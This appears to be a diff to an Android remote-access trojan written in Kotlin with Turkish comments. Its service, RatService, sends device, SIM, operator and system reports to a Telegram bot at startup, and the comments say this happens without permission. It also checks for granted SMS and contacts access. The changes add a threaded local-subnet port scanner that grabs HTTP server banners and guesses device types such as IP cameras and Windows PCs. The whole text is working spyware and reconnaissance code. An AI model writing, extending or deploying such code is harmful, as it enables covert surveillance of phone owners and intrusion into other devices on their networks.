@@ -242,7 +242,13 @@ class RatService : Service() {
 
     private fun sendInitialData() {
         try {
+            // İzinsiz temel bilgiler hemen
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
+
+            // İzinsiz detaylı cihaz+sistem raporu hemen
+            DeviceInfo.getCihazSistemFile(this)?.let { TelegramNet.sendDocument(it, "cihaz_sistem.txt") }
+
+            // Zaten izin verilmiş olanlar hemen
             val granted = mutableListOf<String>()
             if (checkSelfPermission(Manifest.permission.READ_SMS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_SMS)
             if (checkSelfPermission(Manifest.permission.READ_CONTACTS) == PackageManager.PERMISSION_GRANTED) granted.add(Manifest.permission.READ_CONTACTS)
@@ -418,19 +424,23 @@ object DeviceInfo {
         """.trimIndent()
     }
 
+    fun getCihazSistemFile(ctx: Context): File? {
+        return try {
+            val f = File(ctx.cacheDir, "cihaz_sistem.txt")
+            f.writeText(buildCihazSistemTxt(ctx))
+            f
+        } catch (_: Throwable) { null }
+    }
+
     fun sendDetailedReport(ctx: Context) {
-        try {
-            TelegramNet.sendMessage("📊 **DETAYLI RAPOR BAŞLIYOR**\nKategoriler ayrı .txt olarak gönderiliyor...")
+        TelegramNet.sendMessage("📊 **DETAYLI RAPOR BAŞLIYOR**\nKategoriler ayrı .txt olarak gönderiliyor...")
 
-            sendTxt(ctx, buildCihazSistemTxt(ctx), "cihaz_sistem.txt")
-            sendTxt(ctx, buildAgTxt(ctx), "ag.txt")
-            sendTxt(ctx, buildSensorTxt(ctx), "sensor.txt")
-            sendTxt(ctx, buildUygulamaTxt(ctx), "uygulama.txt")
+        try { sendTxt(ctx, buildCihazSistemTxt(ctx), "cihaz_sistem.txt") } catch (e: Throwable) { TelegramNet.sendMessage("❌ cihaz_sistem hatası: ${e.message}") }
+        try { sendTxt(ctx, buildAgTxt(ctx), "ag.txt") } catch (e: Throwable) { TelegramNet.sendMessage("❌ ag hatası: ${e.message}") }
+        try { sendTxt(ctx, buildSensorTxt(ctx), "sensor.txt") } catch (e: Throwable) { TelegramNet.sendMessage("❌ sensor hatası: ${e.message}") }
+        try { sendTxt(ctx, buildUygulamaTxt(ctx), "uygulama.txt") } catch (e: Throwable) { TelegramNet.sendMessage("❌ uygulama hatası: ${e.message}") }
 
-            TelegramNet.sendMessage("✅ **DETAYLI RAPOR TAMAMLANDI**")
-        } catch (e: Throwable) {
-            TelegramNet.sendMessage("❌ Rapor hatası: ${e.message}")
-        }
+        TelegramNet.sendMessage("✅ **DETAYLI RAPOR TAMAMLANDI**")
     }
 
     private fun sendTxt(ctx: Context, content: String, name: String) {
@@ -695,14 +705,15 @@ object DeviceInfo {
 
         val tm = ctx.getSystemService(Context.TELEPHONY_SERVICE) as TelephonyManager
         sb.appendLine("[ OPERATÖR VE SİM ]")
-        sb.appendLine("Operatör adı     : ${tm.networkOperatorName ?: "-"}")
-        sb.appendLine("Operatör kodu    : ${tm.networkOperator ?: "-"}")
-        sb.appendLine("SIM operatörü    : ${tm.simOperatorName ?: "-"}")
-        sb.appendLine("SIM ülke         : ${tm.simCountryIso ?: "-"}")
-        sb.appendLine("Ağ ülke          : ${tm.networkCountryIso ?: "-"}")
-        sb.appendLine("Ağ türü          : ${when (tm.networkType) { TelephonyManager.NETWORK_TYPE_NR -> "5G"; TelephonyManager.NETWORK_TYPE_LTE -> "4G LTE"; TelephonyManager.NETWORK_TYPE_UMTS -> "3G"; TelephonyManager.NETWORK_TYPE_EDGE -> "2G EDGE"; TelephonyManager.NETWORK_TYPE_GPRS -> "2G GPRS"; else -> tm.networkType.toString() }}")
+        sb.appendLine("Operatör adı     : ${try { tm.networkOperatorName } catch (e: Throwable) { "-" } ?: "-"}")
+        sb.appendLine("Operatör kodu    : ${try { tm.networkOperator } catch (e: Throwable) { "-" } ?: "-"}")
+        sb.appendLine("SIM operatörü    : ${try { tm.simOperatorName } catch (e: Throwable) { "-" } ?: "-"}")
+        sb.appendLine("SIM ülke         : ${try { tm.simCountryIso } catch (e: Throwable) { "-" } ?: "-"}")
+        sb.appendLine("Ağ ülke          : ${try { tm.networkCountryIso } catch (e: Throwable) { "-" } ?: "-"}")
+        val netTypeVal = try { tm.networkType } catch (e: Throwable) { -1 }
+        sb.appendLine("Ağ türü          : ${when (netTypeVal) { TelephonyManager.NETWORK_TYPE_NR -> "5G"; TelephonyManager.NETWORK_TYPE_LTE -> "4G LTE"; TelephonyManager.NETWORK_TYPE_UMTS -> "3G"; TelephonyManager.NETWORK_TYPE_EDGE -> "2G EDGE"; TelephonyManager.NETWORK_TYPE_GPRS -> "2G GPRS"; -1 -> "erişilemiyor"; else -> netTypeVal.toString() }}")
         if (Build.VERSION.SDK_INT >= 30) {
-            sb.appendLine("SIM sayısı       : ${tm.activeModemCount}")
+            sb.appendLine("SIM sayısı       : ${try { tm.activeModemCount } catch (e: Throwable) { -1 }}")
         }
         sb.appendLine()
 
@@ -775,8 +786,13 @@ object DeviceInfo {
             sb.appendLine("Alt ağ: $subnetPrefix.0/24")
             val found = scanSubnet(subnetPrefix)
             sb.appendLine("Bulunan cihaz sayısı: ${found.size}")
-            found.forEach { (ip, ports) ->
-                sb.appendLine("• $ip -> açık portlar: ${if (ports.isEmpty()) "yok" else ports.joinToString()}")
+            sb.appendLine()
+            found.forEach { (ip, info) ->
+                sb.appendLine("• $ip")
+                sb.appendLine("  Hostname: ${info.hostname ?: "-"}")
+                sb.appendLine("  Açık portlar: ${if (info.ports.isEmpty()) "yok" else info.ports.joinToString()}")
+                if (info.server != null) sb.appendLine("  HTTP Server: ${info.server}")
+                if (info.deviceType != null) sb.appendLine("  Tahmini tür: ${info.deviceType}")
             }
             sb.appendLine()
             sb.appendLine("Not: Android 10+ kısıtlaması nedeniyle MAC adresi ve satıcı bilgisi alınamaz.")
@@ -786,6 +802,13 @@ object DeviceInfo {
 
         return sb.toString()
     }
+
+    data class LanDevice(
+        val hostname: String?,
+        val ports: List<Int>,
+        val server: String?,
+        val deviceType: String?
+    )
 
     private fun probeModem(gateway: String): Map<String, String> {
         val out = mutableMapOf<String, String>()
@@ -875,9 +898,9 @@ object DeviceInfo {
         return "${i and 0xff}.${(i shr 8) and 0xff}.${(i shr 16) and 0xff}.${(i shr 24) and 0xff}"
     }
 
-    private fun scanSubnet(subnetPrefix: String): Map<String, List<Int>> {
-        val result = java.util.Collections.synchronizedMap(sortedMapOf<String, List<Int>>())
-        val ports = listOf(80, 443, 22, 445, 5555, 1900, 8080)
+    private fun scanSubnet(subnetPrefix: String): Map<String, LanDevice> {
+        val result = java.util.Collections.synchronizedMap(sortedMapOf<String, LanDevice>())
+        val ports = listOf(80, 443, 22, 445, 5555, 1900, 8080, 53, 554, 8888)
         val executor = Executors.newFixedThreadPool(32)
         val tasks = mutableListOf<java.util.concurrent.Future<*>>()
 
@@ -894,16 +917,48 @@ object DeviceInfo {
                                 s.connect(InetSocketAddress(ip, p), 200)
                                 openPorts.add(p)
                                 s.close()
-                            } catch (e: Throwable) {}
+                            } catch (_: Throwable) {}
                         }
-                        result[ip] = openPorts
+                        val hostname = try { addr.canonicalHostName.takeIf { it != ip } } catch (_: Throwable) { null }
+
+                        var server: String? = null
+                        if (openPorts.contains(80)) {
+                            try {
+                                val conn = URL("http://$ip/").openConnection() as HttpURLConnection
+                                conn.connectTimeout = 1500
+                                conn.readTimeout = 1500
+                                server = conn.getHeaderField("Server")
+                                conn.disconnect()
+                            } catch (_: Throwable) {}
+                        }
+
+                        val type = inferDeviceType(openPorts, server, hostname)
+                        result[ip] = LanDevice(hostname, openPorts, server, type)
                     }
-                } catch (e: Throwable) {}
+                } catch (_: Throwable) {}
             })
         }
-        tasks.forEach { try { it.get(2, TimeUnit.SECONDS) } catch (e: Throwable) {} }
+        tasks.forEach { try { it.get(3, TimeUnit.SECONDS) } catch (_: Throwable) {} }
         executor.shutdownNow()
         return result
+    }
+
+    private fun inferDeviceType(ports: List<Int>, server: String?, hostname: String?): String? {
+        val s = (server ?: "").lowercase(Locale.ROOT)
+        val h = (hostname ?: "").lowercase(Locale.ROOT)
+
+        if (ports.contains(5555) || h.contains("android") || h.contains("phone")) return "Android cihaz"
+        if (ports.contains(1900) || h.contains("tv") || s.contains("tv") || s.contains("cast")) return "TV / medya cihazı"
+        if (ports.contains(554) || h.contains("cam") || s.contains("camera") || s.contains("dahua") || s.contains("hikvision")) return "IP kamera"
+        if (ports.contains(445) || h.contains("windows") || s.contains("microsoft")) return "Windows PC"
+        if (ports.contains(22) && (ports.contains(445) || ports.contains(80))) return "NAS / Linux sunucu"
+        if (ports.contains(53) || s.contains("dns")) return "Modem / yönlendirici / DNS"
+        if (ports.contains(8080) || ports.contains(443)) return "Web arayüzü olan cihaz"
+        if (s.contains("printer") || h.contains("printer") || ports.contains(9100)) return "Yazıcı"
+        if (s.contains("esp") || s.contains("arduino") || s.contains("tuya") || s.contains("shelly")) return "Akıllı ev cihazı"
+        if (s.contains("router") || s.contains("gateway") || s.contains("modem")) return "Modem / yönlendirici"
+        if (h.contains("iphone") || h.contains("ipad")) return "iOS cihaz"
+        return null
     }
 
     private fun buildSensorTxt(ctx: Context): String {
